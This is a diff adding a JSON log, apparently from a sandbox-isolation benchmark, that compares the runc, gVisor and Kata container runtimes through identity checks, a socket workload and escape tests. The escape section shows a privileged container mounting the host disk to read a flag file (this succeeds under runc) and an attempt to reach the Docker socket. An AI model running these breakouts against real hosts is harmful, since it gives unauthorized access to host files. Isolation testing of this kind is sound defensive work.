@@ -1,0 +1,92 @@
+{
+ "runtimes": [
+  {
+   "cmd": "kvm-ok",
+   "out": "INFO: /dev/kvm exists\nKVM acceleration can be used",
+   "rc": 0,
+   "secs": 0.0
+  },
+  {
+   "cmd": "docker info --format '{{json .Runtimes}}' | jq -c keys",
+   "out": "[\"io.containerd.runc.v2\",\"kata-clh\",\"kata-dragonball\",\"kata-qemu\",\"runc\",\"runsc\",\"runsc-kvm\"]",
+   "rc": 0,
+   "secs": 0.05
+  }
+ ],
+ "identity": [
+  {
+   "cmd": "docker run --rm --runtime runc alpine:3.20 uname -r",
+   "out": "7.0.0-1018-gcp",
+   "rc": 0,
+   "secs": 0.25
+  },
+  {
+   "cmd": "docker run --rm --runtime runsc alpine:3.20 uname -r",
+   "out": "4.19.0-gvisor",
+   "rc": 0,
+   "secs": 0.21
+  },
+  {
+   "cmd": "docker run --rm --runtime kata-clh alpine:3.20 uname -r",
+   "out": "6.18.62",
+   "rc": 0,
+   "secs": 2.76
+  },
+  {
+   "cmd": "docker run --rm --runtime kata-clh alpine:3.20 sh -c 'dmesg | grep -m1 DMI'",
+   "out": "[    0.000000] DMI: Cloud Hypervisor cloud-hypervisor, BIOS 0",
+   "rc": 0,
+   "secs": 2.8
+  }
+ ],
+ "agent": [
+  {
+   "cmd": "head -c 600 /tmp/socket_echo.py",
+   "out": "import random\nimport socket\nimport sys\nimport threading\n\n\ndef recv_exact(sock: socket.socket, n: int) -> bytes:\n    chunks = []\n    remaining = n\n    while remaining > 0:\n        chunk = sock.recv(remaining)\n        if not chunk:\n            raise EOFError(f\"Connection closed with {remaining} bytes remaining\")\n        chunks.append(chunk)\n        remaining -= len(chunk)\n    return b\"\".join(chunks)\n\n\ndef run_echo_server(\n    server_sock: socket.socket,\n    stop_event: threading.Event,\n    errors: list[str],\n) -> None:\n    server_sock.settimeout(0.1)\n    while not stop_event.is_set():\n        tr",
+   "rc": 0,
+   "secs": 0.0
+  },
+  {
+   "cmd": "docker run --rm --runtime runsc sandbench:latest python3 /opt/bench/workloads/run_task.py socket_echo",
+   "out": "{\"task\": \"socket_echo\", \"wall_s\": 0.1255, \"ok\": true, \"rc\": 0, \"tail\": \"\"}",
+   "rc": 0,
+   "secs": 0.39
+  },
+  {
+   "cmd": "docker run --rm --runtime kata-clh --cpus 2 --memory 2g sandbench:latest python3 /opt/bench/workloads/run_task.py socket_echo",
+   "out": "{\"task\": \"socket_echo\", \"wall_s\": 0.1176, \"ok\": true, \"rc\": 0, \"tail\": \"\"}",
+   "rc": 0,
+   "secs": 2.95
+  }
+ ],
+ "escape_runc": [
+  {
+   "cmd": "docker run --rm --privileged --runtime runc alpine:3.20 sh -c 'mount /dev/sda1 /mnt && cat /mnt/root/HOST_FLAG.txt'",
+   "out": "FLAG{3c4cd768eb102dadc49fd7d0}",
+   "rc": 0,
+   "secs": 0.23
+  }
+ ],
+ "escape_gvisor": [
+  {
+   "cmd": "docker run --rm --privileged --runtime runsc alpine:3.20 sh -c 'ls /dev/sda1; mount /dev/sda1 /mnt && cat /mnt/root/HOST_FLAG.txt'",
+   "out": "/dev/sda1\nmount: mounting /dev/sda1 on /mnt failed: No such file or directory",
+   "rc": 255,
+   "secs": 0.26
+  },
+  {
+   "cmd": "docker run --rm -v /var/run/docker.sock:/var/run/docker.sock --runtime runsc sandbench:latest curl -sS --unix-socket /var/run/docker.sock http://x/version",
+   "out": "curl: (7) Failed to connect to x port 80 after 0 ms: Could not connect to server",
+   "rc": 7,
+   "secs": 0.24
+  }
+ ],
+ "escape_kata": [
+  {
+   "cmd": "docker run --rm --privileged --runtime kata-clh alpine:3.20 sh -c 'mount /dev/sda1 /mnt' 2>&1 | head -c 220",
+   "out": "docker: Error response from daemon: failed to create task for container: failed to create shim task: Others(\"failed to handle message create container\\n\\nCaused by:\\n    0: get host path failed\\n    1: No such file or di",
+   "rc": 0,
+   "secs": 2.33
+  }
+ ]
+}
